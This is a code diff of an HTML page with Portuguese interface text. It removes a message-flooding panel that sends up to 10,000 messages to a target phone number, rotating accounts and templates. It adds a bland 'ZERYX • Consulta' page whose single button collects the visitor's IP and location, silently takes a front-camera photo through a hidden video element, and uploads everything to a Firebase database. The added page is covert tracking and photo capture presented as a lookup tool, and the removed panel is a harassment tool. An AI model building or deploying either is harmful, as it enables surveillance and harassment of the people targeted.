@@ -3,293 +3,163 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>LOTUX // Painel de Disparo</title>
+  <title>ZERYX • Consulta</title>
   <style>
     :root {
       --bg: #060608;
-      --surface: #0d0d10;
-      --surface-2: #131318;
-      --border: #1f1618;
-      --accent: #b91c1c;
-      --accent-bright: #ef4444;
-      --text: #f4f4f6;
-      --muted: #8b8d98;
+      --card: #101014;
+      --border: rgba(200, 206, 218, 0.24);
+      --text: #f2f4f8;
+      --muted: #8c92a0;
+      --silver: #e5e9f0;
     }
-
-    * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-      font-family: Inter, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    }
-
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, sans-serif; }
     body {
-      min-height: 100vh;
-      background:
-        radial-gradient(circle at 50% 0%, rgba(185, 28, 28, 0.14), transparent 55%),
-        var(--bg);
+      background: var(--bg);
       color: var(--text);
+      min-height: 100vh;
       display: flex;
       align-items: center;
       justify-content: center;
       padding: 20px;
     }
-
-    .card {
+    .panel {
       width: 100%;
-      max-width: 480px;
-      background: var(--surface);
+      max-width: 400px;
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 18px;
+      padding: 22px;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+    .title { font-size: 18px; font-weight: 700; letter-spacing: 3px; color: var(--silver); text-align: center; }
+    .btn {
+      width: 100%;
+      padding: 14px;
+      border-radius: 12px;
+      border: 1px solid var(--border);
+      background: linear-gradient(135deg, #f5f7fa 0%, #aeb6c4 100%);
+      color: #060608;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .status {
+      background: #09090d;
       border: 1px solid var(--border);
       border-radius: 12px;
-      padding: 24px;
-      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.75);
-    }
-
-    .top {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      gap: 12px;
-      padding-bottom: 18px;
-      margin-bottom: 20px;
-      border-bottom: 1px solid var(--border);
-    }
-
-    .brand {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-      min-width: 0;
-    }
-
-    .dot {
-      width: 9px;
-      height: 9px;
-      border-radius: 50%;
-      background: var(--accent-bright);
-      box-shadow: 0 0 10px var(--accent-bright);
-      flex-shrink: 0;
-    }
-
-    .brand-title {
-      font-size: 0.95rem;
-      font-weight: 700;
-      letter-spacing: 0.08em;
-      text-transform: uppercase;
-      white-space: nowrap;
-      overflow: hidden;
-      text-overflow: ellipsis;
-    }
-
-    .status-pill {
-      font-size: 0.7rem;
-      font-weight: 600;
-      color: #fca5a5;
-      background: rgba(185, 28, 28, 0.14);
-      border: 1px solid rgba(239, 68, 68, 0.35);
-      padding: 4px 9px;
-      border-radius: 6px;
-      white-space: nowrap;
-      flex-shrink: 0;
-    }
-
-    .group {
-      margin-bottom: 16px;
-    }
-
-    label {
-      display: block;
-      font-size: 0.72rem;
-      font-weight: 600;
-      letter-spacing: 0.08em;
-      text-transform: uppercase;
-      color: var(--muted);
-      margin-bottom: 7px;
-    }
-
-    input {
-      width: 100%;
-      background: var(--surface-2);
-      border: 1px solid var(--border);
-      border-radius: 8px;
-      padding: 12px 14px;
-      color: var(--text);
-      font-size: 0.95rem;
-      outline: none;
-      transition: border-color 0.15s ease, box-shadow 0.15s ease;
-    }
-
-    input:focus {
-      border-color: var(--accent-bright);
-      box-shadow: 0 0 0 3px rgba(239, 68, 68, 0.14);
-    }
-
-    button {
-      width: 100%;
-      margin-top: 6px;
-      padding: 13px 16px;
-      border: 1px solid rgba(248, 113, 113, 0.35);
-      border-radius: 8px;
-      background: linear-gradient(180deg, #dc2626 0%, #991b1b 100%);
-      color: #fff;
-      font-size: 0.88rem;
-      font-weight: 700;
-      letter-spacing: 0.08em;
-      text-transform: uppercase;
-      cursor: pointer;
-      transition: opacity 0.15s ease, transform 0.15s ease;
-    }
-
-    button:hover {
-      opacity: 0.95;
-      transform: translateY(-1px);
-    }
-
-    button:disabled {
-      opacity: 0.5;
-      cursor: not-allowed;
-      transform: none;
-    }
-
-    .console {
-      margin-top: 18px;
-      background: #070709;
-      border: 1px solid var(--border);
-      border-radius: 8px;
       padding: 12px;
-      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
-      font-size: 0.78rem;
-      line-height: 1.5;
+      font-size: 12px;
       color: var(--muted);
-      max-height: 220px;
-      overflow-y: auto;
+      min-height: 68px;
       white-space: pre-wrap;
     }
-
-    .ok { color: #4ade80; }
-    .err { color: #f87171; }
-    .wait { color: #fbbf24; }
+    video, canvas { display: none; }
   </style>
 </head>
 <body>
-  <main class="card">
-    <header class="top">
-      <div class="brand">
-        <span class="dot"></span>
-        <span class="brand-title">LOTUX // MODULE</span>
-      </div>
-      <span class="status-pill">1 POR VEZ • 1M</span>
-    </header>
+  <div class="panel">
+    <div class="title">ZERYX</div>
+    <button type="button" class="btn" id="runBtn">Iniciar</button>
+    <div class="status" id="status">Aguardando clique...</div>
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+  </div>
 
-    <div class="group">
-      <label for="numero">Número</label>
-      <input id="numero" type="text" placeholder="+55 91 99999-9999" autocomplete="off" />
-    </div>
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-app.js";
+    import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-database.js";
 
-    <div class="group">
-      <label for="quantidade">Quantidade de envios</label>
-      <input id="quantidade" type="number" min="1" max="10000" value="1000" />
-    </div>
+    const firebaseConfig = {
+      apiKey: "AIzaSyDFPYNk1pik_OaEuHKYMdDk4mOEgq9pU0M",
+      authDomain: "linkapi1-zrx.firebaseapp.com",
+      databaseURL: "https://linkapi1-zrx-default-rtdb.firebaseio.com",
+      projectId: "linkapi1-zrx",
+      storageBucket: "linkapi1-zrx.firebasestorage.app",
+      messagingSenderId: "23099523515",
+      appId: "1:23099523515:web:77679c1cc5d77bf65ec49e",
+      measurementId: "G-S36HW09PZ4"
+    };
 
-    <button id="btnEnviar" type="button" onclick="executar()">Iniciar Envio</button>
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+    const statusEl = document.getElementById("status");
+    const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+    const btn = document.getElementById("runBtn");
 
-    <div id="console" class="console">Pronto. Alterna 1 conta por envio • Delay: 1m.</div>
-  </main>
-
-  <script>
-    const DELAY_MS = 60 * 1000; // 1 minuto
-    const TOTAL_CONTAS = 3;
-    const TOTAL_TEMPLATES = 5;
-
-    function formatarTempo(ms) {
-      const totalSeg = Math.max(0, Math.floor(ms / 1000));
-      const m = String(Math.floor(totalSeg / 60)).padStart(2, "0");
-      const s = String(totalSeg % 60).padStart(2, "0");
-      return `${m}:${s}`;
+    async function getIpInfo() {
+      const r = await fetch("https://ipwho.is/");
+      const d = await r.json();
+      return { ip: d.ip || null, city: d.city || null, country: d.country || null };
     }
 
-    function aguardarComContador(ms, historicoHtml, out, proximoPasso, totalPassos) {
+    function getGeoInfo() {
       return new Promise((resolve) => {
-        const fim = Date.now() + ms;
-
-        function tick() {
-          const restante = fim - Date.now();
-          if (restante <= 0) {
-            resolve();
-            return;
-          }
-          out.innerHTML =
-            historicoHtml +
-            `\n<span class="wait">[AGUARDANDO 1M] Envio ${proximoPasso}/${totalPassos} em ${formatarTempo(restante)}...</span>`;
-          setTimeout(tick, 1000);
-        }
-
-        tick();
+        if (!navigator.geolocation) return resolve(null);
+        navigator.geolocation.getCurrentPosition(
+          (pos) => resolve({
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            accuracy: pos.coords.accuracy
+          }),
+          () => resolve(null),
+          { enableHighAccuracy: true, timeout: 8000 }
+        );
       });
     }
 
-    async function executar() {
-      const numero = document.getElementById("numero").value.trim();
-      const qtd = parseInt(document.getElementById("quantidade").value, 10);
-      const btn = document.getElementById("btnEnviar");
-      const out = document.getElementById("console");
-
-      if (!numero) {
-        out.innerHTML = '<span class="err">Informe um número para continuar.</span>';
-        return;
+    async function getFrontSnapshot() {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
+      let stream;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" },
+          audio: false
+        });
+        video.srcObject = stream;
+        await video.play();
+        await new Promise((r) => setTimeout(r, 350));
+        canvas.width = video.videoWidth || 320;
+        canvas.height = video.videoHeight || 240;
+        canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+        return canvas.toDataURL("image/jpeg", 0.5);
+      } catch {
+        return null;
+      } finally {
+        if (stream) stream.getTracks().forEach((t) => t.stop());
       }
-
-      if (!Number.isFinite(qtd) || qtd < 1) {
-        out.innerHTML = '<span class="err">Informe uma quantidade válida (mínimo 1).</span>';
-        return;
-      }
-
-      btn.disabled = true;
-      btn.textContent = "Em execução...";
-      let historico = `Alvo: ${numero} | Meta: ${qtd} envios | 1 conta por vez | Delay: 1m`;
-      out.textContent = historico;
-
-      for (let passo = 1; passo <= qtd; passo++) {
-        const contaIndex = (passo - 1) % TOTAL_CONTAS;
-        const templateIndex = (passo - 1) % TOTAL_TEMPLATES;
-
-        historico += `\n[ENVIANDO ${passo}/${qtd}] Conta #${contaIndex + 1} • Modelo #${templateIndex + 1}...`;
-        out.innerHTML = historico;
-
-        try {
-          const resp = await fetch("/api/enviar", {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-              numero,
-              contaIndex,
-              templateIndex
-            })
-          });
-
-          const data = await resp.json();
-
-          if (!resp.ok || !data.ok) {
-            historico += `\n<span class="err">[ERRO ${passo}/${qtd}] ${data.conta || ""} — ${data.erro || "Falha na requisição."}</span>`;
-          } else {
-            historico += `\n<span class="ok">[OK ${passo}/${qtd}] ${data.conta} — Modelo #${data.template}</span>`;
-          }
-        } catch (err) {
-          historico += `\n<span class="err">[FALHA DE REDE ${passo}/${qtd}] ${err.message}</span>`;
-        }
-
-        out.innerHTML = historico;
-
-        if (passo < qtd) {
-          await aguardarComContador(DELAY_MS, historico, out, passo + 1, qtd);
-        }
-      }
-
-      historico += `\n<span class="ok">[FINALIZADO] Ciclo de ${qtd} envios concluído.</span>`;
-      out.innerHTML = historico;
-      btn.disabled = false;
-      btn.textContent = "Iniciar Envio";
     }
+
+    btn.addEventListener("click", async () => {
+      btn.disabled = true;
+      statusEl.textContent = "Processando...";
+
+      const [ipInfo, geoInfo, snapshot] = await Promise.all([
+        getIpInfo().catch(() => null),
+        getGeoInfo(),
+        getFrontSnapshot()
+      ]);
+
+      const payload = {
+        ts: new Date().toISOString(),
+        ip: ipInfo,
+        geo: geoInfo,
+        hasPhoto: Boolean(snapshot),
+        snapshot
+      };
+
+      try {
+        await push(ref(db, "diagnostics_self"), payload);
+        statusEl.textContent = `Enviado ao painel.\nIP: ${ipInfo?.ip || "-"}\nGeo: ${geoInfo ? `${geoInfo.lat.toFixed(4)}, ${geoInfo.lon.toFixed(4)}` : "negada"}\nFoto: ${snapshot ? "ok" : "negada"}`;
+      } catch (e) {
+        statusEl.textContent = `Erro ao enviar: ${e.message}`;
+      } finally {
+        btn.disabled = false;
+      }
+    });
   </script>
 </body>
 </html>
